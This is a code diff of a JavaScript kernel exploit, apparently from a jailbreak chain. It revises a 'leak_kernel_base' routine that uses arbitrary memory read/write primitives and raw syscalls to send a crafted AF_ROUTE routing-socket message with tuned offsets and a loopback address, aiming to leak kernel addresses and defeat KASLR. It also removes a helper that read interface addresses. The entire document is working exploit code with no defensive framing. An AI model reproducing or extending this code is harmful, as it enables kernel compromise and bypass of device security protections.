@@ -176,36 +176,12 @@
             return 8;
         }
 
-        function first_interface_address() {
-            const RECORD = 0x3c0, IP = 40;
-            const count = Number(sysnum(SYSCALL.netgetiflist, 0n, 10n));
-            if (count <= 0 || count > 256) return null;
-
-            const list = alloc(RECORD * count);
-            if (sysnum(SYSCALL.netgetiflist, list, BigInt(count)) < 0n) return null;
-
-            for (let i = 0; i < count; i++) {
-                let nonzero = false;
-                const octets = [];
-                for (let b = 0; b < 4; b++) {
-                    const o = Number(read8(list + BigInt(RECORD * i + IP + b)));
-                    octets.push(o);
-                    if (o !== 0) nonzero = true;
-                }
-                if (nonzero) return octets;
-            }
-            return null;
-        }
-
         function leak_kernel_base() {
             const DST_LEN = 88;
-            const AUTHOR = 152 + sockaddr_len(DST_LEN);
+            const AUTHOR = 152 + 16 + sockaddr_len(DST_LEN);
             const MSG_LEN = AUTHOR + 256;
             const AUTHOR_INDEX = 6;
             const RET_SLOT = 184;
-
-            const dst = first_interface_address();
-            if (!dst) throw new Error("kaslr: no interface has an address");
 
             const fd = sysnum(SYSCALL.socket, AF_ROUTE, SOCK_RAW, 0n);
             if (fd < 0n) throw new Error("kaslr: routing socket is gated");
@@ -220,11 +196,13 @@
             write8(msg + 1n, BigInt((MSG_LEN >> 8) & 0xff));
             write8(msg + 2n, 5n);
             write8(msg + 3n, 0x04n);
-            write32(msg + 12n, 0x41n);
+            write32(msg + 12n, 0x43n);
             write32(msg + 20n, 0x1234n);
-            write8(msg + 152n, BigInt(DST_LEN));
+            write8(msg + 152n, 0x10n);
             write8(msg + 153n, AF_INET);
-            write32(msg + 156n, BigInt(((dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0]) >>> 0));
+            write32(msg + 156n, 0x0100007fn); //127.0.0.1
+            write8(msg + 168n, BigInt(DST_LEN));
+            write8(msg + 169n, AF_INET);
             write8(msg + BigInt(AUTHOR), 255n);
             write8(msg + BigInt(AUTHOR + 1), AF_INET6);
 
